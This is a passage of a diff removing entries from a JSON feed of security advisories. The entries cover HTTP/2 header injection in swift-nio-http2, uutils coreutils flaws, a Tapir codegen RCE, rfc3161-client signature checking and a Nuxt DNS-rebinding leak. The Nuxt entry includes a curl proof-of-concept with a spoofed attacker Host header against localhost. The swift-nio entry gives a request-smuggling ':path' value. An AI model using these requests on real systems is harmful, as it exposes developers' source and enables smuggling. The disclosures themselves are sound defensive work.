-      "ghsaId": "GHSA-q3g2-m552-3r9c",
-      "cve": "CVE-2026-64785",
-      "cwe": "CWE-113",
-      "sev": "medium",
-      "summary": "swift-nio-http2: Missing CR/LF/NUL validation in header values",
-      "description": "## Summary\n\nSwiftNIO HTTP/2 was missing validation on inbound HEADERS frames that let\nCR, LF, NUL, SP and other control characters reach an HTTP/1.1 backend\nthrough NIOHTTP2's HTTP/2-to-HTTP/1 codec, enabling HTTP request smuggling\nor response splitting.\n\n## Impact\n\nTwo related gaps in inbound header validation, against any application\nusing HTTP2ToHTTP1Codec (or HTTP2FramePayloadToHTTP1Codec) to front an\nHTTP/1.1 backend:\n\nRegular header field values were only checked against a forbidden-name\nlist (connection, transfer-encoding, proxy-connection, keep-alive,\nupgrade); the value itself was never inspected. An attacker-controlled\nregular header field value containing CR or LF passed validation and, once\nserialized as `name: value CRLF` by the codec, terminated the field early\nand injected extra header lines into the outbound HTTP/1.1 message.\n\nPseudo-header values (`:path` in particular) were only checked against\nCR, LF and NUL. A `:path` value containing SP serializes into the\nrequest-target of `METHOD SP request-target SP HTTP-version CRLF`, so a\nvalue like `/a HTTP/1.1` produces `GET /a HTTP/1.1 HTTP/1.1` — a\nparser-differential request line depending on whether a downstream reader\ntakes the first or last SP-delimited token as the version.\n\nNeither of these is reachable on a stock pipeline: NIOHTTP1's outbound\nvalidator (`enableOutboundHeaderValidation`, on by default) already rejects\nthese characters on write. The exposure is pipelines that skip outbound\nvalidation, or any code that reads validated-looking `HTTPRequestHead.headers`\nand forwards the values on trusting that HTTP/2 already checked them.\n\n## Fix\n\nFixed in 48bfd90 and 45bdf67.\n\n## Mitigation\n\nUpgrade to 1.45.0",
-      "publishedAt": "2026-07-24T21:52:10Z",
-      "updatedAt": "2026-12-04T17:03:41Z",
-      "url": "https://github.com/advisories/GHSA-q3g2-m552-3r9c",
-      "references": [
-        "https://github.com/apple/swift-nio-http2/security/advisories/GHSA-q3g2-m552-3r9c",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-64785",
-        "https://github.com/apple/swift-nio-http2/commit/45bdf670248be5f16ec0340e125dca285536f0fb",
-        "https://github.com/apple/swift-nio-http2/commit/48bfd9067d7d1d15c4789440127a0cf36222ea43",
-        "https://github.com/apple/swift-nio-http2/releases/tag/1.45.0",
-        "https://github.com/advisories/GHSA-q3g2-m552-3r9c"
-      ],
-      "patchUrls": [
-        "https://github.com/apple/swift-nio-http2/commit/45bdf670248be5f16ec0340e125dca285536f0fb",
-        "https://github.com/apple/swift-nio-http2/commit/48bfd9067d7d1d15c4789440127a0cf36222ea43"
-      ],
-      "packages": [],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2026-35376",
-      "ghsaId": "GHSA-9rv8-9hvg-92mq",
-      "cve": "CVE-2026-35376",
-      "cwe": "CWE-59",
-      "sev": "medium",
-      "summary": "chcon: recursive relabel not anchored to traversal dirfd (TOCTOU)",
-      "description": "`chcon` resolved recursive targets from `fts_accpath` with a fresh path lookup, so traversal and the SELinux get/set were not bound to traversal directory state. A privileged recursive relabel can be redirected to unintended objects under rename/symlink races. Fix opens targets with `openat` against the traversal cwd fd before the SELinux operation.\n\n**Fixed in 0.10.0** (PR #12566, commit 7cfc74e47ffab452663be6842d788a5164d9688b): recursive relabel resolution is anchored to the traversal dirfd.\n\n---\n_Zellic private finding (zellic-ext/coreutils-private PR #120). Reported in the Zellic *uutils coreutils Program Security Assessment* (for Canonical, Jan 2026), audited commit `3a07ffc5a9bd4c283e75afa548ba1f1957bad242`._",
-      "publishedAt": "2026-11-20T16:39:34Z",
-      "updatedAt": "2026-11-20T16:39:35Z",
-      "url": "https://github.com/advisories/GHSA-9rv8-9hvg-92mq",
-      "references": [
-        "https://github.com/uutils/coreutils/security/advisories/GHSA-9rv8-9hvg-92mq",
-        "https://github.com/uutils/coreutils/pull/11402",
-        "https://github.com/uutils/coreutils/commit/7cfc74e47ffab452663be6842d788a5164d9688b",
-        "https://github.com/advisories/GHSA-9rv8-9hvg-92mq"
-      ],
-      "patchUrls": [
-        "https://github.com/uutils/coreutils/pull/11402",
-        "https://github.com/uutils/coreutils/commit/7cfc74e47ffab452663be6842d788a5164d9688b"
-      ],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "uu_chcon",
-          "lt": "0.10.0",
-          "id": "CVE-2026-35376",
-          "ghsaId": "GHSA-9rv8-9hvg-92mq",
-          "cve": "CVE-2026-35376",
-          "cwe": "CWE-59",
-          "sev": "medium",
-          "note": "chcon: recursive relabel not anchored to traversal dirfd (TOCTOU)"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2026-35377",
-      "ghsaId": "GHSA-xhrc-7f76-vh96",
-      "cve": "CVE-2026-35377",
-      "cwe": "CWE-20",
-      "sev": "low",
-      "summary": "uu_env incorrectly rejects backslashes within single-quoted strings accepted by GNU env",
-      "description": "In `env -S`, GNU keeps backslashes literal inside single quotes (except `\\\\` and `\\'`); uutils errors on sequences like `\\a`. This is the backslash-handling issue of the broader `-S`/`--split-string` parsing divergence.\n```\nenv -S\"printf %s '\\''\\\\x'\\''\"   # GNU prints \\x ; uutils: invalid sequence '\\x' in -S (125)\n```\n\n---\n_Zellic private finding (zellic-ext/coreutils-private PR #117). Reported in the Zellic *uutils coreutils Program Security Assessment* (for Canonical, Jan 2026), audited commit `3a07ffc5a9bd4c283e75afa548ba1f1957bad242`._",
-      "publishedAt": "2026-11-20T16:36:31Z",
-      "updatedAt": "2026-11-20T16:36:32Z",
-      "url": "https://github.com/advisories/GHSA-xhrc-7f76-vh96",
-      "references": [
-        "https://github.com/uutils/coreutils/security/advisories/GHSA-xhrc-7f76-vh96",
-        "https://github.com/uutils/coreutils/pull/11512",
-        "https://github.com/uutils/coreutils/commit/9d7a0e849109c82262ac2d65324739aac690200f",
-        "https://github.com/advisories/GHSA-xhrc-7f76-vh96"
-      ],
-      "patchUrls": [
-        "https://github.com/uutils/coreutils/pull/11512",
-        "https://github.com/uutils/coreutils/commit/9d7a0e849109c82262ac2d65324739aac690200f"
-      ],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "uu_env",
-          "lt": "0.10.0",
-          "id": "CVE-2026-35377",
-          "ghsaId": "GHSA-xhrc-7f76-vh96",
-          "cve": "CVE-2026-35377",
-          "cwe": "CWE-20",
-          "sev": "low",
-          "note": "uu_env incorrectly rejects backslashes within single-quoted strings accepted by GNU env"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2026-76090",
-      "ghsaId": "GHSA-gpcc-36pq-8qxr",
-      "cve": "CVE-2026-76090",
-      "cwe": "CWE-94",
-      "sev": "high",
-      "summary": "Tapir: Construction/decode RCE via property name -> raw case-class field (tapir-openapi-codegen)",
-      "description": "The OpenAPI code generator (tapir-openapi-codegen-core) builds Scala source by string templating and emitted several names/values from the (untrusted) OpenAPI document without escaping or validation, allowing injection of arbitrary Scala that runs at generated-code compile time and/or endpoint-assembly time (build/codegen-time RCE from an attacker-controlled spec).\n\nThis advisory covers the full class of sinks, all sharing one root cause and one fix (PR #5395, commit e015939b7): object property names (-> case-class fields), query/header/path parameter names (-> endpoint input DSL), and operation tags (-> .tags(List(...))). The fix routes identifier-position names through validation/quoting and string-literal values through JavaEscape.escapeString.\n\nConsolidates the separately-reported query-param (GHSA-h3vr-jggp-jw5v), header-param (GHSA-3pjr-m3pf-r66v) and tag (GHSA-jc99-w66r-pcx5) sinks, which are the same issue.",
-      "publishedAt": "2026-11-19T20:39:27Z",
-      "updatedAt": "2026-11-19T20:39:27Z",
-      "url": "https://github.com/advisories/GHSA-gpcc-36pq-8qxr",
-      "references": [
-        "https://github.com/softwaremill/tapir/security/advisories/GHSA-gpcc-36pq-8qxr",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-76090",
-        "https://github.com/softwaremill/tapir/pull/5395",
-        "https://github.com/softwaremill/tapir/commit/e015939b78df2de0fa3d3b8ed02961425e02145e",
-        "https://github.com/softwaremill/tapir/releases/tag/v1.13.27",
-        "https://github.com/advisories/GHSA-gpcc-36pq-8qxr"
-      ],
-      "patchUrls": [
-        "https://github.com/softwaremill/tapir/pull/5395",
-        "https://github.com/softwaremill/tapir/commit/e015939b78df2de0fa3d3b8ed02961425e02145e"
-      ],
-      "packages": [
-        {
-          "ecosystem": "maven",
-          "name": "com.softwaremill.sttp.tapir:tapir-openapi-codegen-core",
-          "lt": "1.13.27",
-          "id": "CVE-2026-76090",
-          "ghsaId": "GHSA-gpcc-36pq-8qxr",
-          "cve": "CVE-2026-76090",
-          "cwe": "CWE-94",
-          "sev": "high",
-          "note": "Tapir: Construction/decode RCE via property name -> raw case-class field (tapir-openapi-codegen)"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2025-52556",
-      "ghsaId": "GHSA-6qhv-4h7r-2g9m",
-      "cve": "CVE-2025-52556",
-      "cwe": "CWE-347",
-      "sev": "critical",
-      "summary": "rfc3161-client has insufficient verification for timestamp response signatures",
-      "description": "### Impact\n\n`rfc3161-client` 1.0.2 and earlier contain a flaw in their timestamp response signature verification logic. In particular, it performs chain verification against the TSR's embedded certificates up to the trusted root(s), but fails to verify the TSR's own signature against the timestamping leaf certificates. Consequently, vulnerable versions perform insufficient signature validation to properly consider a TSR verified, as the attacker can introduce _any_ TSR signature so long as the embedded leaf chains up to some root TSA.\n\n### Patches\n\nUsers should immediately upgrade to `rfc3161-client` 1.0.3 or later.\n\n### Workarounds\n\nThere is no workaround possible. Users should immediately upgrade to a fixed version.",
-      "publishedAt": "2025-06-20T18:08:40Z",
-      "updatedAt": "2026-11-16T16:20:56Z",
-      "url": "https://github.com/advisories/GHSA-6qhv-4h7r-2g9m",
-      "references": [
-        "https://github.com/trailofbits/rfc3161-client/security/advisories/GHSA-6qhv-4h7r-2g9m",
-        "https://github.com/trailofbits/rfc3161-client/commit/724a184f953e3f171f85cb223871172b41b0d0dc",
-        "https://nvd.nist.gov/vuln/detail/CVE-2025-52556",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/rfc3161-client/PYSEC-2026-525.yaml",
-        "https://pypi.org/project/rfc3161-client",
-        "https://github.com/advisories/GHSA-6qhv-4h7r-2g9m"
-      ],
-      "patchUrls": [
-        "https://github.com/trailofbits/rfc3161-client/commit/724a184f953e3f171f85cb223871172b41b0d0dc"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "rfc3161-client",
-          "lt": "1.0.3",
-          "id": "CVE-2025-52556",
-          "ghsaId": "GHSA-6qhv-4h7r-2g9m",
-          "cve": "CVE-2025-52556",
-          "cwe": "CWE-347",
-          "sev": "critical",
-          "note": "rfc3161-client has insufficient verification for timestamp response signatures"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2026-128072",
-      "ghsaId": "GHSA-x2wv-5868-p7v2",
-      "cve": "CVE-2026-128072",
-      "cwe": "CWE-346",
-      "sev": "low",
-      "summary": "@nuxt/webpack-builder and @nuxt/rspack-builder dev server serves built source to DNS rebinding pages",
-      "description": "### Summary\n\nWhen using the webpack or rspack builder, the dev server serves built client chunks to any request whose `Host` header matches its `Origin`/`Referer`, or that carries `Sec-Fetch-Site: same-origin`. After a DNS rebinding attack both headers name the attacker's hostname, so a malicious page opened while `nuxt dev` is running can read `/_nuxt/*.js` and exfiltrate the app's source. This bypasses the same-origin check added for [GHSA-4gf7-ff8x-hq99](https://github.com/nuxt/nuxt/security/advisories/GHSA-4gf7-ff8x-hq99), [GHSA-6m52-m754-pw2g](https://github.com/nuxt/nuxt/security/advisories/GHSA-6m52-m754-pw2g) and [GHSA-x6qj-4h56-5rj5](https://github.com/nuxt/nuxt/security/advisories/GHSA-x6qj-4h56-5rj5).\n\n### Impact\n\nA developer runs `nuxt dev` with `builder: 'webpack'` or `builder: 'rspack'` (the default config is enough; `--host` is not required) and opens a page on an attacker-controlled hostname, for example `http://rebind.attacker.example:3000/`. The attacker then re-points that hostname at `127.0.0.1`. Requests from the page now reach the dev server as same-origin requests:\n\n```bash\ncurl -H 'Host: rebind.attacker.example:3000' -H 'Sec-Fetch-Site: same-origin' http://127.0.0.1:3000/_nuxt/app.js\n# 200, with the compiled modules\n```\n\nThe page can read the response with `fetch`, which exposes the compiled source and its inline source maps, module identifiers, the developer's local filesystem paths, and any developer-controlled values inlined into the client bundle (for example through a custom `DefinePlugin`). With rspack, the HMR websocket also accepts connections from the rebound hostname. Private `runtimeConfig` is not part of the client bundle.\n\nThe attacker needs to know or guess the dev server port and to time the DNS change. Chrome 142+ and other Chromium-based browsers that enforce [Local Network Access restrictions](https://developer.chrome.com/release-notes/142#local_network_access_restrictions) prompt before a public page can reach a loopback address.\n\nThe default Vite builder is not affected: Vite rejects unknown `Host` headers through `server.allowedHosts`. Production builds are not affected.\n\n### Patches\n\nFixed in `@nuxt/webpack-builder` 4.6.4 and `@nuxt/rspack-builder` 4.6.4. The dev middleware now rejects requests whose `Host` header is not `localhost`, `*.localhost`, an IP address, or a hostname allowed by the new `devServer.allowedHosts` option or by `vite.server.allowedHosts`, before any `Sec-Fetch-Site`/`Origin`/`Referer` chec",
-      "publishedAt": "2026-11-16T15:00:09Z",
-      "updatedAt": "2026-11-16T15:00:13Z",
-      "url": "https://github.com/advisories/GHSA-x2wv-5868-p7v2",
-      "references": [
-        "https://github.com/nuxt/nuxt/security/advisories/GHSA-x2wv-5868-p7v2",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-128072",
-        "https://github.com/nuxt/nuxt/commit/3c9645326a2b3f5cfa09c9a935db9b1825d560e7",
-        "https://github.com/nuxt/nuxt/commit/3e1c7964e6843e1c5f218867a4ccd4cd00ad9ebb",
-        "https://github.com/nuxt/nuxt/commit/8c11d965dad5bfc58d4c25e796915aec045acb78",
-        "https://github.com/nuxt/nuxt/commit/f8d64c9aa773a033596532365d455890da9da197",
-        "https://github.com/nuxt/nuxt/releases/tag/v4.6.4",
-        "https://github.com/advisories/GHSA-x2wv-5868-p7v2"
-      ],
-      "patchUrls": [
-        "https://github.com/nuxt/nuxt/commit/3c9645326a2b3f5cfa09c9a935db9b1825d560e7",
-        "https://github.com/nuxt/nuxt/commit/3e1c7964e6843e1c5f218867a4ccd4cd00ad9ebb",
-        "https://github.com/nuxt/nuxt/commit/8c11d965dad5bfc58d4c25e796915aec045acb78",
-        "https://github.com/nuxt/nuxt/commit/f8d64c9aa773a033596532365d455890da9da197"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@nuxt/webpack-builder",
-          "ge": "4.0.0",
-          "lt": "4.6.4",
-          "id": "CVE-2026-128072",
-          "ghsaId": "GHSA-x2wv-5868-p7v2",
-          "cve": "CVE-2026-128072",
-          "cwe": "CWE-346",
-          "sev": "low",
-          "note": "@nuxt/webpack-builder and @nuxt/rspack-builder dev server serves built source to DNS rebinding pages"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@nuxt/webpack-builder",
-          "ge": "3.0.0",
-          "lt": "4.0.0",
-          "id": "CVE-2026-128072",
-          "ghsaId": "GHSA-x2wv-5868-p7v2",
-          "cve": "CVE-2026-128072",
-          "cwe": "CWE-346",
-          "sev": "low",
-          "note": "@nuxt/webpack-builder and @nuxt/rspack-builder dev server serves built source to DNS rebinding pages"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@nuxt/rspack-builder",
-          "ge": "4.0.0",
-          "lt": "4.6.4",
-          "id": "CVE-2026-128072",
-          "ghsaId": "GHSA-x2wv-5868-p7v2",
-          "cve": "CVE-2026-128072",
-          "cwe": "CWE-346",
-          "sev": "low",
-          "note": "@nuxt/webpack-builder and @nuxt/rspack-builder dev server serves built source to DNS rebinding pages"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@nuxt/rspack-builder",
-          "ge": "3.12.2",
-          "lt": "4.0.0",
-          "id": "CVE-2026-128072",
-          "ghsaId": "GHSA-x2wv-5868-p7v2",
-          "cve": "CVE-2026-128072",
-          "cwe": "CWE-346",
-          "sev": "low",
-          "note": "@nuxt/webpack-builder and @nuxt/rspack-builder dev server serves built source to DNS rebinding pages"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
     }
   ]
 }
